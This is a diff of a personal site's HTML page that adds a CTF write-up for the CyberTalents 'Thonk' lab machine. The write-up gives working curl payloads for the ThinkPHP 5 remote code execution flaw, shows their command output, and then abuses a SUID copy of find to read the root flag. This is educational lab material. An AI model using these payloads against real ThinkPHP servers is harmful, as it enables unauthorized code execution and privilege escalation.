@@ -4,14 +4,23 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#07090d">
-  <meta name="description" content="CTF challenge write-up by Hussain Mohamed (humo8dy), with technical notes and investigation details.">
-  <title>CTF Write-up — humo8dy</title>
+  <meta name="description" content="Exploit a vulnerable web application to validate remote code execution, then perform controlled host reconnaissance in the CyberTalents lab.">
+  <meta name="robots" content="index,follow">
+  <meta property="og:title" content="Thonk — CyberTalents / Machines | humo8dy">
+  <meta property="og:description" content="Exploit a vulnerable web application to validate remote code execution, then perform controlled host reconnaissance in the CyberTalents lab.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://humo8dy.github.io/ctfs/cybertalents/machines/thonk/">
+  <meta name="twitter:card" content="summary">
+  <link rel="canonical" href="https://humo8dy.github.io/ctfs/cybertalents/machines/thonk/">
+  <title>Thonk — CyberTalents / Machines | humo8dy</title>
+  <link rel="icon" type="image/svg+xml" href="/assets/images/favicon.svg">
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
   <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500;600&family=Space+Grotesk:wght@400;500;600;700&display=swap" rel="stylesheet">
-  <link rel="stylesheet" href="/assets/css/style.css?v=20261220-readable-arch">
-  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-toc-fix">
-  <script src="/assets/js/ctf-kb.js?v=20261229-toc-fix" defer></script>
+  <link rel="stylesheet" href="/assets/css/style.css?v=20261229-static-ctf">
+  <link rel="stylesheet" href="/assets/css/ctf-kb.css?v=20261229-static-ctf">
+  <script src="/assets/js/ctf-writeup.js?v=20261229-static-ctf" defer></script>
+  
 </head>
 <body class="kb-body" data-writeup-id="cybertalents-thonk">
   <a class="skip-link" href="#kb-main">Skip to content</a>
@@ -19,35 +28,98 @@
     <div class="kb-topbar-inner">
       <a class="kb-brand" href="/" aria-label="Hussain Mohamed home">HM<span>/</span>HUMO8DY</a>
       <nav class="kb-top-nav" aria-label="Write-up navigation">
-        <a class="kb-home-link" href="/">Home</a><a href="/experience/">Experience</a><a href="/projects/">Projects</a>
-        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a><a href="/contact/">Contact</a>
+        <a class="kb-home-link" href="/">Home</a>
+        <a href="/experience/">Experience</a>
+        <a href="/projects/">Projects</a>
+        <a class="kb-nav-active" href="/ctfs/" aria-current="page">CTFs</a>
+        <a href="/contact/">Contact</a>
         <a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">Source repository ↗</a>
       </nav>
     </div>
   </header>
   <main class="kb-shell" id="kb-main">
-    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb">
-      <a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span>
-    </nav>
+    <nav class="kb-breadcrumbs" id="kb-breadcrumbs" aria-label="Breadcrumb"><a href="/">Home</a><span class="kb-crumb-sep">›</span><a href="/ctfs/">CTFs</a><span class="kb-crumb-sep">›</span><span>CyberTalents</span><span class="kb-crumb-sep">›</span><a href="/ctfs/?category=Machines">Machines</a><span class="kb-crumb-sep">›</span><span class="kb-breadcrumb-current">Thonk</span></nav>
     <section class="kb-writeup-top" aria-labelledby="kb-writeup-title">
-      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / CATEGORY</div>
-      <h1 id="kb-writeup-title">Loading write-up…</h1>
-      <p class="kb-writeup-summary" id="kb-writeup-summary">Loading the local Markdown source.</p>
-      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"></div>
+      <div class="kb-writeup-kicker" id="kb-writeup-kicker">CYBERTALENTS / MACHINES</div>
+      <h1 id="kb-writeup-title">Thonk</h1>
+      <p class="kb-writeup-summary" id="kb-writeup-summary">Exploit a vulnerable web application to validate remote code execution, then perform controlled host reconnaissance in the CyberTalents lab.</p>
+      <div class="kb-meta-bar" id="kb-meta-bar" aria-label="Write-up metadata"><span class="kb-meta-item"><strong>PLATFORM</strong>CyberTalents</span><span class="kb-meta-item"><strong>CATEGORY</strong>Machines</span><span class="kb-meta-item"><strong>DIFFICULTY</strong>Easy</span></div>
       <div class="kb-writeup-actions">
-        <a class="kb-raw-link" id="kb-raw-link" href="#" target="_blank" rel="noopener noreferrer">VIEW RAW MARKDOWN ON GITHUB</a>
-        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"></span><span id="kb-next"></span></div>
+        <a class="kb-raw-link" id="kb-raw-link" href="https://github.com/humo8dy/CTF/blob/main/Cybertalents/Machines/Thonk/README.md" target="_blank" rel="noopener noreferrer">VIEW SOURCE MARKDOWN ON GITHUB</a>
+        <div class="kb-prev-next" aria-label="Previous and next write-ups"><span id="kb-previous"><a href="/ctfs/cybertalents/machines/remote/">← Remote</a></span><span id="kb-next"><a href="/ctfs/cybertalents/malware-reverse-engineering/d00r/">D00r →</a></span></div>
       </div>
     </section>
     <section class="kb-article-layout" aria-label="Write-up contents">
-      <aside class="kb-toc"><h2>On this page / Contents</h2><nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><span>Generating table of contents…</span></nav></aside>
-      <article class="kb-article">
-        <div class="kb-markdown" id="kb-markdown"><div class="kb-loading">Loading the write-up…</div></div>
+      <aside class="kb-toc">
+        <h2>On this page / Contents</h2>
+        <nav class="kb-toc-list" id="kb-toc-list" aria-label="Table of contents"><a href="#thonk-cybertalents-ctf-write-up" data-target-id="thonk-cybertalents-ctf-write-up" data-level="2">Thonk - CyberTalents CTF Write-up</a><a href="#1-executive-summary" data-target-id="1-executive-summary" data-level="2">1. Executive Summary</a><a href="#2-reconnaissance-initial-access-rce" data-target-id="2-reconnaissance-initial-access-rce" data-level="2">2. Reconnaissance &amp;amp; Initial Access (RCE)</a><a href="#output" data-target-id="output" data-level="2">Output</a><a href="#3-enumeration" data-target-id="3-enumeration" data-level="2">3. Enumeration</a><a href="#output_1" data-target-id="output_1" data-level="2">Output</a><a href="#4-privilege-escalation-finding-suid-binaries" data-target-id="4-privilege-escalation-finding-suid-binaries" data-level="2">4. Privilege Escalation &amp;amp; Finding SUID Binaries</a><a href="#5-exploitation-flag-retrieval" data-target-id="5-exploitation-flag-retrieval" data-level="2">5. Exploitation &amp;amp; Flag Retrieval</a></nav>
+      </aside>
+      <article class="kb-article" aria-labelledby="kb-writeup-title">
+        <div class="kb-markdown" id="kb-markdown"><h2 id="thonk-cybertalents-ctf-write-up">Thonk - CyberTalents CTF Write-up</h2>
+<ul>
+<li><strong>Challenge Name:</strong> Thonk</li>
+<li><strong>Platform:</strong> CyberTalents</li>
+<li><strong>Category:</strong> Web / Machines</li>
+<li><strong>Difficulty:</strong> Easy</li>
+<li><strong>Objective:</strong> Exploit a Remote Code Execution (RCE) vulnerability, perform local reconnaissance, leverage a misconfigured SUID binary, and extract the root flag.</li>
+</ul>
+<hr>
+<h2 id="1-executive-summary">1. Executive Summary</h2>
+<p>"Thonk" is a beginner-friendly CTF challenge featuring an instance running an outdated <strong>ThinkPHP V5</strong> framework. By leveraging a known Remote Code Execution (RCE) vulnerability via method spoofing and parameter manipulation, I achieve initial code execution as the <code>www-data</code> user. Following local enumeration, I identify a custom SUID binary that allows us to escalate our privileges and retrieve the flag from <code>/root/flag</code>.</p>
+<hr>
+<h2 id="2-reconnaissance-initial-access-rce">2. Reconnaissance &amp; Initial Access (RCE)</h2>
+<p>Upon analyzing the target application, I identify that the web application runs on <strong>ThinkPHP V5</strong>. ThinkPHP versions 5.0.x are historically vulnerable to a well-documented RCE vulnerability stemming from improper handling of request methods and filters (<code>_method=__construct</code>).</p>
+<p>I craft a malicious HTTP <code>POST</code> request targeting <code>index.php?s=captcha</code> to test command execution via the <code>system</code> filter:</p>
+<blockquote>
+<p>curl -X POST "<a href="http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha" target="_blank" rel="noopener noreferrer">http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha</a>" \
+     -d "_method=__construct&amp;filter[]=system&amp;method=get&amp;server[REQUEST_METHOD]=id"</p>
+</blockquote>
+<h2 id="output">Output</h2>
+<p>uid=33(www-data) gid=33(www-data) groups=33(www-data)</p>
+<p>This confirms successful Remote Code Execution (RCE) under the low-privileged www-data service account.</p>
+<h2 id="3-enumeration">3. Enumeration</h2>
+<p>With code execution established, I inspect the current web root directory to understand the application structure and environment configuration:   </p>
+<blockquote>
+<p>curl -s -X POST "<a href="http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha" target="_blank" rel="noopener noreferrer">http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha</a>"  -d "_method=__construct&amp;filter[]=system&amp;method=get&amp;server[REQUEST_METHOD]=ls+-la"</p>
+</blockquote>
+<h2 id="output_1">Output</h2>
+<p>total 20
+drwxrwxr-x. 1 www-data www-data  109 Dec 10  2018 .
+drwxr-xr-x. 1 www-data www-data   21 Jan 11  2019 ..
+-rw-rw-r--. 1 www-data www-data  216 Dec 10  2018 .htaccess
+-rw-rw-r--. 1 www-data www-data 1150 Dec 10  2018 favicon.ico
+-rw-rw-r--. 1 www-data www-data  766 Dec 10  2018 index.php
+-rw-rw-r--. 1 www-data www-data   24 Dec 10  2018 robots.txt
+-rw-rw-r--. 1 www-data www-data  840 Dec 10  2018 router.php
+drwxrwxr-x. 1 www-data www-data   24 Dec 10  2018 static</p>
+<h2 id="4-privilege-escalation-finding-suid-binaries">4. Privilege Escalation &amp; Finding SUID Binaries</h2>
+<blockquote>
+<p>curl -X POST "<a href="http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha" target="_blank" rel="noopener noreferrer">http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha</a>"  -d "_method=__construct&amp;filter[]=system&amp;method=get&amp;server[REQUEST_METHOD]=find / -perm -u=s -type f 2&gt;/dev/null"</p>
+</blockquote>
+<p>/bin/mount
+/bin/su
+/bin/umount
+/home/max/find
+/usr/bin/chfn
+/usr/bin/chsh
+/usr/bin/gpasswd
+/usr/bin/newgrp
+/usr/bin/passwd</p>
+<p>Analysis:
+Among standard system binaries, an anomalous executable stands out: /home/max/find.
+Because it carries the SUID bit and belongs to a privileged context, executing it allows us to run standard find commands with elevated permissions.</p>
+<h2 id="5-exploitation-flag-retrieval">5. Exploitation &amp; Flag Retrieval</h2>
+<p>I leverage the custom SUID binary /home/max/find to target the protected root flag located at /root/flag. By utilizing the -exec argument of the find utility, I can execute the cat command directly through the privileged binary:</p>
+<blockquote>
+<p>curl -s -X POST "<a href="http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha" target="_blank" rel="noopener noreferrer">http://cdcamol2z7oimz50gmdvww87a1v585l3n1jwfqz6o-web.cybertalentslabs.com/index.php?s=captcha</a>"  -d "_method=__construct&amp;filter[]=system&amp;method=get&amp;server[REQUEST_METHOD]=%2Fhome%2Fmax%2ffind+%2Froot%2fflag+-exec+cat+%7B%7D+%5c%3b"</p>
+</blockquote>
+<p>Output:
+flag{REDACTED}</p></div>
         <div class="kb-article-end"><a href="/ctfs/">← BACK TO CTF EXPLORER</a><a href="https://github.com/humo8dy/CTF" target="_blank" rel="noopener noreferrer">SOURCE REPOSITORY ↗</a></div>
       </article>
     </section>
   </main>
-  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>CHALLENGE NOTES · TECHNICAL EVIDENCE · REDACTED FLAGS</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
+  <footer class="kb-footer"><div class="kb-shell kb-footer-inner"><span>HUMO8DY / CTF KNOWLEDGE BASE</span><span>DOCUMENT THE PROCESS · UNDERSTAND THE WEAKNESS · LEARN THE DEFENSE</span><a href="/ctfs/">ALL CTFs ↑</a></div></footer>
   <div class="kb-toast" id="kb-toast" role="status" aria-live="polite"></div>
 </body>
 </html>
